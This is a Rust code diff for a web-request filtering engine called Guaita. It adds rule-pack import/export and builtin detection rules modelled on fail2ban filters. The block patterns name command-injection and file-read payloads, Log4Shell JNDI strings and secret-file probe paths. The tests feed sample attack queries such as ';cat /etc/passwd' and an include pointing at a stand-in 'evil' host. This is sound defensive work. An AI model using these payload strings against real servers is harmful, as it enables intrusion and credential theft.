@@ -32,6 +32,9 @@ use serde_json::{Value, json};
 
 /// Rule cap: nothing beyond this is checked on the hot path.
 pub const MAX_RULES: usize = 200;
+/// A rule pack: the library as a file another installation can read.
+pub const PACK_FORMAT: &str = "guaita-rules";
+pub const PACK_VERSION: u32 = 1;
 /// Cap on tracked (rule, IP) keys. 100k ≈ 12 MB, the budget from the report.
 pub const MAX_TRACKED: usize = 100_000;
 /// Activity samples kept for the panel.
@@ -262,6 +265,20 @@ pub struct RulePatch {
     pub window_s: Option<u64>,
     #[serde(default)]
     pub action: Option<Action>,
+}
+
+/// What an import did, entry by entry: the panel shows it as it is instead of a bare "ok".
+#[derive(Debug, Default, Serialize)]
+pub struct ImportReport {
+    pub imported: Vec<Rule>,
+    pub updated: Vec<Rule>,
+    pub skipped: Vec<ImportSkip>,
+}
+
+#[derive(Debug, Clone, Serialize)]
+pub struct ImportSkip {
+    pub name: String,
+    pub reason: String,
 }
 
 impl Rule {
@@ -937,6 +954,146 @@ impl RuleStore {
         Ok(true)
     }
 
+    /// The library as a file another installation can read. By default only the rules somebody
+    /// made here travel: the builtins ship with the product and importing them elsewhere only
+    /// produces a wall of skipped names. `include_builtins` is for reading the whole set.
+    pub fn export_pack(&self, include_builtins: bool) -> Value {
+        let inner = self.inner.lock().unwrap();
+        let rules: Vec<Rule> = inner
+            .rules
+            .iter()
+            .filter(|compiled| compiled.rule.is_global())
+            .filter(|compiled| include_builtins || !compiled.rule.builtin)
+            .map(|compiled| compiled.rule.clone())
+            .collect();
+        json!({
+            "format": PACK_FORMAT,
+            "version": PACK_VERSION,
+            "product": format!("Guaita {}", env!("CARGO_PKG_VERSION")),
+            "exported_at_ms": now_ms(),
+            "rules": rules,
+        })
+    }
+
+    /// Imports a pack (`{"rules": […]}`, a Guaita export or a bare array). Every rule arrives as
+    /// a library rule of this installation: the id is regenerated, the host and the builtin flag
+    /// are dropped, and nothing is bound to a host — enabling it there stays a decision.
+    ///
+    /// A rule whose name already exists is skipped, or updated in place with `replace` (its
+    /// `enabled`, its `dry_run` and the host bindings stay as they are, so a reimport of a fixed
+    /// pack does not switch anything back on). Builtins are never touched.
+    pub fn import_pack(&self, value: &Value, replace: bool) -> Result<ImportReport, String> {
+        let items: Vec<Value> = match value {
+            Value::Array(items) => items.clone(),
+            Value::Object(map) => {
+                if let Some(format) = map.get("format").and_then(|format| format.as_str())
+                    && format != PACK_FORMAT
+                {
+                    return Err(format!("that is not a Guaita rule pack (format: {format})"));
+                }
+                if let Some(version) = map.get("version").and_then(|version| version.as_u64())
+                    && version > PACK_VERSION as u64
+                {
+                    return Err(format!(
+                        "the pack was written by a newer Guaita (version {version})"
+                    ));
+                }
+                match map.get("rules") {
+                    Some(Value::Array(items)) => items.clone(),
+                    _ => return Err("the file has no `rules` list".to_string()),
+                }
+            }
+            _ => return Err("the file is not a rule pack".to_string()),
+        };
+        // An empty list is a legitimate pack (an installation with no rules of its own): it
+        // imports nothing and says so, instead of failing like a broken file.
+        let mut report = ImportReport::default();
+        let mut inner = self.inner.lock().unwrap();
+        for item in items {
+            let mut incoming: Rule = match serde_json::from_value(item) {
+                Ok(rule) => rule,
+                Err(err) => {
+                    report.skipped.push(ImportSkip {
+                        name: String::new(),
+                        reason: format!("invalid rule: {err}"),
+                    });
+                    continue;
+                }
+            };
+            // What arrives is a definition, not a position: ids and hosts are local to the file
+            // they came from, and a builtin is product text that already exists here.
+            incoming.id.clear();
+            incoming.builtin = false;
+            incoming.builtin_rev = 0;
+            incoming.host_id.clear();
+            incoming.created_at_ms = 0;
+            let name = incoming.name.trim().to_string();
+            if name.is_empty() {
+                report.skipped.push(ImportSkip {
+                    name: String::new(),
+                    reason: "the rule has no name".to_string(),
+                });
+                continue;
+            }
+            let existing = inner
+                .rules
+                .iter()
+                .position(|compiled| compiled.rule.name.eq_ignore_ascii_case(&name));
+            if let Some(index) = existing {
+                if inner.rules[index].rule.builtin {
+                    report.skipped.push(ImportSkip {
+                        name,
+                        reason: "a builtin rule carries that name".to_string(),
+                    });
+                    continue;
+                }
+                if !replace {
+                    report.skipped.push(ImportSkip {
+                        name,
+                        reason: "a rule with that name already exists".to_string(),
+                    });
+                    continue;
+                }
+                let id = inner.rules[index].rule.id.clone();
+                let mut updated = inner.rules[index].rule.clone();
+                updated.description = incoming.description;
+                updated.when = incoming.when;
+                updated.threshold = incoming.threshold;
+                updated.window_s = incoming.window_s;
+                updated.action = incoming.action;
+                if let Err(err) = validate(&updated) {
+                    report.skipped.push(ImportSkip { name, reason: err });
+                    continue;
+                }
+                let compiled = Compiled::try_new(updated.clone())?;
+                inner.rules[index] = compiled;
+                inner.counters.retain(|(rule_id, _), _| rule_id != &id);
+                report.updated.push(updated);
+                continue;
+            }
+            if inner.rules.len() >= MAX_RULES {
+                report.skipped.push(ImportSkip {
+                    name,
+                    reason: format!("maximum of {MAX_RULES} rules"),
+                });
+                continue;
+            }
+            if let Err(err) = validate(&incoming) {
+                report.skipped.push(ImportSkip { name, reason: err });
+                continue;
+            }
+            incoming.id = unique_id(&inner, "", &name)?;
+            incoming.created_at_ms = now_ms();
+            inner.rules.push(Compiled::try_new(incoming.clone())?);
+            report.imported.push(incoming);
+        }
+        if !report.imported.is_empty() || !report.updated.is_empty() {
+            inner.dom_cache.clear();
+            self.persist_rules_locked(&inner);
+        }
+        Ok(report)
+    }
+
     /// Active ban for an IP, if there is one.
     pub fn is_banned(&self, ip: &str) -> Option<Ban> {
         if ip.trim().is_empty() {
@@ -1434,7 +1591,7 @@ impl Compiled {
                 .map_err(|err| format!("{field}: {err}"))
         };
         Ok(Compiled {
-            path: compile(&rule.when.path, "ruta")?,
+            path: compile(&rule.when.path, "path")?,
             query: compile(&rule.when.query, "query")?,
             agent: compile(&rule.when.agent, "user-agent")?,
             rule,
@@ -1899,7 +2056,7 @@ fn compile_all(rules: &[Rule]) -> Vec<Compiled> {
 
 /// Version of the builtin rule text. Bumping it when names or descriptions are touched makes
 /// existing installations adopt the new text at startup.
-const BUILTIN_REV: u32 = 3;
+const BUILTIN_REV: u32 = 4;
 
 fn rule(
     id: &str,
@@ -1930,6 +2087,11 @@ fn rule(
 /// The rules that ship with the product. They answer "what can I do with this?":
 /// the common exploits from Nginx Proxy Manager, the fail2ban login case, the 404 storm of a
 /// directory scanner and a simulated example of known scanners.
+///
+/// The behaviours of `exploits-shell`, `probe-404`, `auth-failures`, `write-flood`,
+/// `limit-429`, `refused-444`, `scraper-agents` and `bad-request-storm` follow the filters of
+/// hexydec/fail2ban-rules (MIT); the conditions are written for this engine, which sees the
+/// request and the status instead of a log line, so they are not translations of those regexes.
 pub fn builtin_rules() -> Vec<Rule> {
     let mut list = vec![
         rule(
@@ -2057,7 +2219,181 @@ pub fn builtin_rules() -> Vec<Rule> {
                 ..Action::default()
             },
         ),
+        rule(
+            "exploits-shell",
+            "Exploits · command execution and file wrappers",
+            "Payloads that only appear when somebody is trying to run a command or read a local \
+             file: php://input, expect://, data:text/html, ;cat /etc/passwd, |sh, $(…) and \
+             backticks, /proc/self/environ, the JNDI string of Log4Shell. It looks at the query \
+             string, where they arrive; a 403 answers without reaching the app.",
+            Conditions {
+                query: r"(?i)(php://(input|filter|stdin)|expect://|data:text/html|;\s*(cat|id|whoami|uname|curl|wget|nc|bash|sh)\b|\|\s*(ba|z)?sh\b|\$\(|`[^`]+`|/etc/(passwd|shadow)|/proc/self/environ|\$\{jndi:|allow_url_(include|fopen)=|auto_prepend_file=)".to_string(),
+                ..Conditions::default()
+            },
+            0,
+            0,
+            Action {
+                kind: ActionKind::Block,
+                ..Action::default()
+            },
+        ),
+        rule(
+            "probe-404",
+            "Probing for secrets and backups",
+            "Three `not found` answers within ten minutes whose path is a name only a probe asks \
+             for — .env, .git, .aws, dump.sql, wp-config.php, phpinfo, actuator, swagger, \
+             id_rsa, server-status… — → 1 h ban, escalating. The exploits rule already answers a \
+             single one of these with 404; this one acts on whoever insists.",
+            Conditions {
+                path: r"(?i)(^|[/_.-])(env|git|svn|aws|azure|gcp|terraform|tfstate|backup|bak|dump|sql|sqlite|mdb|conf|config|settings|secrets?|credentials|passwd|shadow|id_(rsa|dsa|ecdsa|ed25519)|wp-config|phpinfo|phpmyadmin|adminer|actuator|swagger|heapdump|threaddump|ds_store|htaccess|htpasswd|npmrc|netrc|server-status)([/_.?-]|$)".to_string(),
+                status: vec![404],
+                ..Conditions::default()
+            },
+            3,
+            600,
+            Action {
+                kind: ActionKind::Ban,
+                ttl_s: 3600,
+                escalate: vec![3600, 21_600, 86_400, 604_800],
+                max_per_day: 3,
+                ..Action::default()
+            },
+        ),
+        rule(
+            "auth-failures",
+            "Authentication failures outside the login",
+            "Twenty 401/403 within half an hour from the same IP → 1 h ban, escalating. The login \
+             brute-force rule handles the login paths; this one covers the protected areas that \
+             are not a login form (basic auth on a folder, an API key check, a private \
+             download). The threshold is high on purpose: a person can mistype a password a few \
+             times.",
+            Conditions {
+                status: vec![401, 403],
+                ..Conditions::default()
+            },
+            20,
+            1800,
+            Action {
+                kind: ActionKind::Ban,
+                ttl_s: 3600,
+                escalate: vec![3600, 21_600, 86_400, 604_800],
+                max_per_day: 2,
+                ..Action::default()
+            },
+        ),
+        rule(
+            "write-flood",
+            "Write flood (simulation)",
+            "Fifty POSTs within ten minutes from the same IP, counted when the app accepted or \
+             rejected the body (200, 201, 204, 302, 400, 422, 500) → 1 h ban. Authentication and \
+             `not found` answers are left to the rules for those statuses, so a write is not \
+             counted twice. It ships in simulation because an editor working a CMS posts a lot \
+             and this engine cannot exclude /admin or /wp-json from a regex: watch it first.",
+            Conditions {
+                method: "POST".to_string(),
+                status: vec![200, 201, 202, 204, 207, 302, 303, 400, 422, 500],
+                ..Conditions::default()
+            },
+            50,
+            600,
+            Action {
+                kind: ActionKind::Ban,
+                ttl_s: 3600,
+                escalate: vec![3600, 21_600, 86_400],
+                max_per_day: 2,
+                ..Action::default()
+            },
+        ),
+        rule(
+            "limit-429",
+            "Rate limit insisted on",
+            "Five 429 within ten minutes from the same IP → 1 h ban, escalating. The per-host \
+             limits (`limits`) answer 429 to whoever goes over them; this rule bans the client \
+             that keeps coming back instead of slowing down.",
+            Conditions {
+                status: vec![429],
+                ..Conditions::default()
+            },
+            5,
+            600,
+            Action {
+                kind: ActionKind::Ban,
+                ttl_s: 3600,
+                escalate: vec![3600, 21_600, 86_400],
+                max_per_day: 2,
+                ..Action::default()
+            },
+        ),
+        rule(
+            "refused-444",
+            "Refused by the vhost (444)",
+            "Three requests answered with 444 within ten minutes → 1 h ban. nginx only sends 444 \
+             where the configuration decided to drop the connection without answering, so the \
+             judgement is the site's; the rule only acts on the client that insists on paths it \
+             has already been refused.",
+            Conditions {
+                status: vec![444],
+                ..Conditions::default()
+            },
+            3,
+            600,
+            Action {
+                kind: ActionKind::Ban,
+                ttl_s: 3600,
+                escalate: vec![3600, 86_400],
+                max_per_day: 2,
+                ..Action::default()
+            },
+        ),
+        rule(
+            "bad-request-storm",
+            "Malformed requests (400)",
+            "Fifteen 400 within ten minutes from the same IP → 1 h ban. A browser does not send \
+             malformed requests; a fuzzer, a hand-written script and a scanner do, and nginx (or \
+             the app) answers 400.",
+            Conditions {
+                status: vec![400],
+                ..Conditions::default()
+            },
+            15,
+            600,
+            Action {
+                kind: ActionKind::Ban,
+                ttl_s: 3600,
+                escalate: vec![3600, 21_600, 86_400],
+                max_per_day: 2,
+                ..Action::default()
+            },
+        ),
+        rule(
+            "scraper-agents",
+            "Libraries and empty user agents (simulation)",
+            "Three requests within ten minutes whose User-Agent is a library default (curl, \
+             wget, python-requests, Go-http-client, okhttp, axios, PostmanRuntime, PowerShell, \
+             HeadlessChrome…) or missing altogether → 24 h ban. It ships in simulation because \
+             your own monitors, cron jobs and deploy hooks use exactly those names: give each \
+             one its own User-Agent and then turn the simulation off.",
+            Conditions {
+                agent: r"(?i)(^$|^-$|(curl|wget|python-requests|python|go-http-client|okhttp|axios|postmanruntime|node-fetch|java|ruby|php|powershell|deno|bun|scrapy|headlesschrome|libwww-perl|guzzlehttp|httpclient)([/\s;]|$))".to_string(),
+                ..Conditions::default()
+            },
+            3,
+            600,
+            Action {
+                kind: ActionKind::Ban,
+                ttl_s: 86_400,
+                escalate: vec![86_400, 604_800],
+                max_per_day: 2,
+                ..Action::default()
+            },
+        ),
     ];
+    // The two that need the operator to look at their own traffic before they ban anybody.
+    for id in ["write-flood", "scraper-agents"] {
+        if let Some(rule) = list.iter_mut().find(|rule| rule.id == id) {
+            rule.dry_run = true;
+        }
+    }
     // The scanner example ships in simulation: it is the "look before you enable" lesson.
     if let Some(scanner) = list.iter_mut().find(|rule| rule.id == "scanner-agents") {
         scanner.dry_run = true;
@@ -2167,7 +2503,8 @@ mod tests {
     #[test]
     fn a_storm_of_404s_bans_the_scanner() {
         let (store, _dir) = temp_store();
-        let scan = info("/wp-admin/setup-config.php", "", "203.0.113.60");
+        // A neutral path: one that probes for secrets is banned by its own rule much sooner.
+        let scan = info("/blog/entrada-que-no-existe", "", "203.0.113.60");
         for hit in 1..20 {
             assert!(
                 store.observe_response(&scan, 404).is_none(),
@@ -2178,7 +2515,7 @@ mod tests {
             .observe_response(&scan, 404)
             .expect("ban on the twentieth 404");
         assert_eq!(ban.rule_id, "scanner-404-storm");
-        assert_eq!(ban.evidence[0].path, "/wp-admin/setup-config.php");
+        assert_eq!(ban.evidence[0].path, "/blog/entrada-que-no-existe");
 
         // Only a 404 counts, and the private allowlist is never banned.
         let ok = info("/", "", "203.0.113.61");
@@ -2686,5 +3023,357 @@ mod tests {
         // The builtin only has a path: that is fine; with neither path nor query, no.
         rule.when.path.clear();
         assert!(validate(&rule).is_err());
+    }
+
+    // ─── The builtins added from the fail2ban filter set ───
+
+    /// Matches a builtin exactly as the engine does.
+    fn builtin_matches(id: &str, req: &RequestInfo<'_>) -> bool {
+        let rule = builtin_rules()
+            .into_iter()
+            .find(|rule| rule.id == id)
+            .unwrap_or_else(|| panic!("no builtin {id}"));
+        matches_request(&Compiled::try_new(rule).expect("compiles"), req)
+    }
+
+    fn request<'a>(path: &'a str, query: &'a str, agent: &'a str) -> RequestInfo<'a> {
+        RequestInfo {
+            host_id: "web",
+            method: "GET",
+            path,
+            query,
+            client_ip: "198.51.100.7",
+            user_agent: agent,
+        }
+    }
+
+    #[test]
+    fn every_builtin_compiles() {
+        for rule in builtin_rules() {
+            Compiled::try_new(rule.clone()).unwrap_or_else(|err| panic!("{}: {err}", rule.id));
+            validate(&rule).unwrap_or_else(|err| panic!("{}: {err}", rule.id));
+        }
+    }
+
+    #[test]
+    fn the_shell_rule_catches_payloads_and_leaves_queries_alone() {
+        for query in [
+            "c=;cat /etc/passwd",
+            "f=php://input",
+            "u=file:///etc/passwd",
+            "x=${jndi:ldap://host/a}",
+            "c=$(id)",
+            "c=|sh",
+            "include=auto_prepend_file=http://evil/x",
+        ] {
+            assert!(
+                builtin_matches("exploits-shell", &request("/", query, "Mozilla/5.0")),
+                "{query}"
+            );
+        }
+        for query in [
+            "",
+            "q=precio&tax=2",
+            "s=catalogo",
+            "id=42&page=3",
+            "a=1&b=2",
+        ] {
+            assert!(
+                !builtin_matches("exploits-shell", &request("/", query, "Mozilla/5.0")),
+                "{query}"
+            );
+        }
+    }
+
+    #[test]
+    fn the_probe_rule_knows_paths_and_leaves_ordinary_words_alone() {
+        for path in [
+            "/.env",
+            "/.git/config",
+            "/.aws/credentials",
+            "/blog/wp-config.php",
+            "/backups/dump.sql",
+            "/actuator/health",
+            "/server-status",
+        ] {
+            assert!(
+                builtin_matches("probe-404", &request(path, "", "Mozilla/5.0")),
+                "{path}"
+            );
+        }
+        for path in [
+            "/",
+            "/index.html",
+            "/api/envios",
+            "/productos/configurador",
+            "/blog/como-configurar-mi-router",
+        ] {
+            assert!(
+                !builtin_matches("probe-404", &request(path, "", "Mozilla/5.0")),
+                "{path}"
+            );
+        }
+    }
+
+    #[test]
+    fn the_scraper_rule_matches_libraries_and_a_missing_agent() {
+        for agent in [
+            "",
+            "-",
+            "curl/8.5.0",
+            "Wget/1.21",
+            "python-requests/2.31.0",
+            "Go-http-client/1.1",
+            "PostmanRuntime/7.36.0",
+            "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 HeadlessChrome/120.0",
+        ] {
+            assert!(
+                builtin_matches("scraper-agents", &request("/", "", agent)),
+                "{agent:?}"
+            );
+        }
+        for agent in [
+            "Mozilla/5.0 (X11; Linux x86_64) Firefox/141.0",
+            "Mozilla/5.0 (iPhone; CPU iPhone OS 18_0 like Mac OS X) Safari/604.1",
+            "TransMule/1.0 (+https://example.com/bot)",
+        ] {
+            assert!(
+                !builtin_matches("scraper-agents", &request("/", "", agent)),
+                "{agent:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn three_probes_ban_the_scanner() {
+        let (store, _dir) = temp_store();
+        let req = request("/.env", "", "Mozilla/5.0");
+        let req = RequestInfo {
+            client_ip: "198.51.100.9",
+            ..req
+        };
+        assert!(store.observe_response(&req, 404).is_none());
+        assert!(store.observe_response(&req, 404).is_none());
+        let ban = store
+            .observe_response(&req, 404)
+            .expect("the third probe bans");
+        assert_eq!(ban.rule_id, "probe-404", "{ban:?}");
+        assert!(store.is_banned("198.51.100.9").is_some());
+        // A path that is not a probe is left to the 404 storm, which needs twenty.
+        assert!(
+            store
+                .observe_response(&request("/blog/entrada-vieja", "", "Mozilla/5.0"), 404)
+                .is_none()
+        );
+    }
+
+    #[test]
+    fn the_write_flood_only_counts_writes_the_app_answered() {
+        let rule = builtin_rules()
+            .into_iter()
+            .find(|rule| rule.id == "write-flood")
+            .expect("write-flood");
+        assert!(rule.is_response_rule());
+        assert!(rule.dry_run, "it ships in simulation");
+        assert_eq!(rule.when.method, "POST");
+        assert!(rule.when.status.contains(&200) && rule.when.status.contains(&500));
+        assert!(!rule.when.status.contains(&401) && !rule.when.status.contains(&404));
+    }
+
+    // ─── Rule packs ───
+
+    fn portable_rule(name: &str) -> Rule {
+        Rule {
+            id: String::new(),
+            name: name.to_string(),
+            description: "a portable example".to_string(),
+            enabled: true,
+            dry_run: false,
+            builtin: false,
+            builtin_rev: 0,
+            host_id: String::new(),
+            when: Conditions {
+                query: "(?i)union.+select".to_string(),
+                ..Conditions::default()
+            },
+            threshold: 0,
+            window_s: 0,
+            action: Action {
+                kind: ActionKind::Block,
+                ..Action::default()
+            },
+            created_at_ms: 0,
+        }
+    }
+
+    #[test]
+    fn a_pack_travels_to_another_installation() {
+        let (source, _dir) = temp_store();
+        let created = source
+            .create(portable_rule("SQL in the query (mine)"))
+            .expect("created");
+        // Only what somebody made here travels: the builtins ship with the product.
+        let pack = source.export_pack(false);
+        assert_eq!(pack["format"], json!(PACK_FORMAT));
+        assert_eq!(pack["version"], json!(PACK_VERSION));
+        let exported = pack["rules"].as_array().expect("rules");
+        assert_eq!(exported.len(), 1, "{exported:?}");
+        assert_eq!(exported[0]["name"], json!(created.name));
+        // …and the whole set is there when it is asked for, to read it.
+        let full = source.export_pack(true);
+        assert_eq!(
+            full["rules"].as_array().map(Vec::len),
+            Some(builtin_rules().len() + 1)
+        );
+
+        let (target, _dir2) = temp_store();
+        let report = target.import_pack(&pack, false).expect("import");
+        assert_eq!(report.imported.len(), 1, "{:?}", report.skipped);
+        assert!(report.skipped.is_empty(), "{:?}", report.skipped);
+        let landed = target.get(&report.imported[0].id).expect("stored");
+        assert_eq!(landed.name, created.name);
+        assert!(!landed.builtin);
+        assert!(landed.host_id.is_empty());
+        assert_eq!(landed.when.query, created.when.query);
+        // Nothing is bound: enabling it on a host stays a decision.
+        assert!(
+            !target
+                .host_bindings("web")
+                .iter()
+                .any(|binding| binding.rule_id == landed.id)
+        );
+    }
+
+    #[test]
+    fn a_bare_array_is_a_pack_too() {
+        let (store, _dir) = temp_store();
+        let report = store
+            .import_pack(
+                &json!([{
+                    "name": "Bare rule",
+                    "when": { "path": "^/zona" },
+                    "action": { "kind": "block" }
+                }]),
+                false,
+            )
+            .expect("import");
+        assert_eq!(report.imported.len(), 1, "{:?}", report.skipped);
+        assert_eq!(report.imported[0].id, "bare-rule");
+    }
+
+    #[test]
+    fn import_skips_what_it_cannot_use_and_says_why() {
+        let (store, _dir) = temp_store();
+        let pack = json!({
+            "format": PACK_FORMAT,
+            "version": PACK_VERSION,
+            "rules": [
+                { "name": "Broken regex", "when": { "path": "x(" }, "action": { "kind": "block" } },
+                { "name": "Login brute force", "when": { "status": [401] }, "action": { "kind": "ban" } },
+                { "name": "Duplicate", "when": { "path": "^/a" }, "action": { "kind": "block" } },
+                { "name": "Duplicate", "when": { "path": "^/b" }, "action": { "kind": "block" } },
+                { "name": "No conditions", "when": {}, "action": { "kind": "block" } }
+            ]
+        });
+        let report = store.import_pack(&pack, false).expect("import");
+        assert_eq!(report.imported.len(), 1, "{:?}", report.skipped);
+        assert_eq!(report.imported[0].name, "Duplicate");
+        let reasons: Vec<&str> = report
+            .skipped
+            .iter()
+            .map(|skip| skip.reason.as_str())
+            .collect();
+        assert!(
+            reasons.iter().any(|reason| reason.starts_with("path:")),
+            "{reasons:?}"
+        );
+        assert!(
+            reasons
+                .iter()
+                .any(|reason| reason == &"a builtin rule carries that name")
+        );
+        assert!(
+            reasons
+                .iter()
+                .any(|reason| reason == &"a rule with that name already exists")
+        );
+        assert!(
+            reasons
+                .iter()
+                .any(|reason| reason == &"the rule has no conditions")
+        );
+    }
+
+    #[test]
+    fn a_foreign_file_is_refused() {
+        let (store, _dir) = temp_store();
+        assert!(
+            store
+                .import_pack(&json!({ "format": "fail2ban" }), false)
+                .is_err()
+        );
+        assert!(store.import_pack(&json!({ "rules": [] }), false).is_ok());
+        assert!(store.import_pack(&json!({ "hosts": [] }), false).is_err());
+        assert!(store.import_pack(&json!("texto"), false).is_err());
+        assert!(
+            store
+                .import_pack(
+                    &json!({ "format": PACK_FORMAT, "version": 99, "rules": [] }),
+                    false
+                )
+                .is_err(),
+            "a newer pack is not guessed at"
+        );
+    }
+
+    #[test]
+    fn replace_updates_in_place_and_never_touches_a_builtin() {
+        let (store, _dir) = temp_store();
+        let first = json!({ "rules": [{
+            "name": "Mine",
+            "description": "v1",
+            "when": { "path": "^/uno" },
+            "action": { "kind": "block" }
+        }]});
+        let created = store
+            .import_pack(&first, false)
+            .expect("import")
+            .imported
+            .remove(0);
+        // The operator turned it off on one host: a reimport must not switch it back on.
+        store
+            .upsert_binding(
+                "web",
+                Binding {
+                    rule_id: created.id.clone(),
+                    enabled: false,
+                    dry_run: None,
+                    action: None,
+                },
+            )
+            .expect("binding");
+
+        let second = json!({ "rules": [
+            { "name": "Mine", "description": "v2", "when": { "path": "^/dos" }, "action": { "kind": "block" } },
+            { "name": "Login brute force", "when": { "status": [401] }, "action": { "kind": "ban" } }
+        ]});
+        let report = store.import_pack(&second, true).expect("reimport");
+        assert_eq!(report.updated.len(), 1, "{:?}", report.skipped);
+        assert_eq!(report.imported.len(), 0);
+        assert!(
+            report
+                .skipped
+                .iter()
+                .any(|skip| skip.reason == "a builtin rule carries that name")
+        );
+        let updated = store.get(&created.id).expect("still there");
+        assert_eq!(updated.description, "v2");
+        assert_eq!(updated.when.path, "^/dos");
+        let binding = store
+            .host_bindings("web")
+            .into_iter()
+            .find(|binding| binding.rule_id == created.id)
+            .expect("binding");
+        assert!(!binding.enabled, "the host's decision survives a reimport");
     }
 }
